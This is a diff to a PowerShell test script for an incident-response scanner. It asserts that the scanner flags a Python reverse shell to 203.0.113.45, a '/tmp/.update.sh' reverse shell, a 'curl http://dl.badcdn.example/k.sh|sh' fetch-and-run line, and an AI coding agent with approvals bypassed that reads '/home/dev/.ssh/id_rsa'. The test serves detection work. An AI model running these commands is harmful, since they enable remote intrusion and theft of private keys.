@@ -100,6 +100,14 @@ Has $web 'MEDIUM' 'HASHES' 'hash lookup: /home/dev/tools/scan\.py'
 $cand = @(Import-Csv (Join-Path (Join-Path $level2 $web) 'Sha1Candidates.csv'))
 Check ($cand.Count -eq 3) "web01 Sha1Candidates.csv: 3 candidates, /usr/bin/ls whitelisted, /opt/app/bin/server below threshold (got $($cand.Count))"
 
+Write-Host 'web01 decoding and script files'
+Has $web 'HIGH' 'BASH' 'Reverse shell: python3 -c .*→ decoded: .*s\.connect\(\("203\.0\.113\.45",4446\)'
+Has $web 'HIGH' 'LIVE_RESPONSE' 'Script /tmp/\.update\.sh.*reverse shell to 203\.0\.113\.45:4445'
+Has $web 'HIGH' 'LIVE_RESPONSE' 'Script /tmp/run\.py.*curl http://dl\.badcdn\.example/k\.sh\|sh'
+Check (-not (Findings $web | Where-Object { ($_.Text + ' ' + $_.Detail) -match 'notes\.txt' })) 'web01: a text file in /tmp is not a script'
+$disc = Get-Content (Join-Path $level2 'iocs_discovered.txt') -Raw -Encoding UTF8
+Check ($disc -match 'http://dl\.badcdn\.example/k\.sh') 'URL only seen after rot13 goes to iocs_discovered.txt'
+
 Write-Host 'db01 AI coding agents'
 Has $db 'HIGH' 'AIAGENT' 'approvals disabled \(bypassPermissions\)'
 Has $db 'HIGH' 'AIAGENT' 'cat /home/dev/\.ssh/id_rsa'
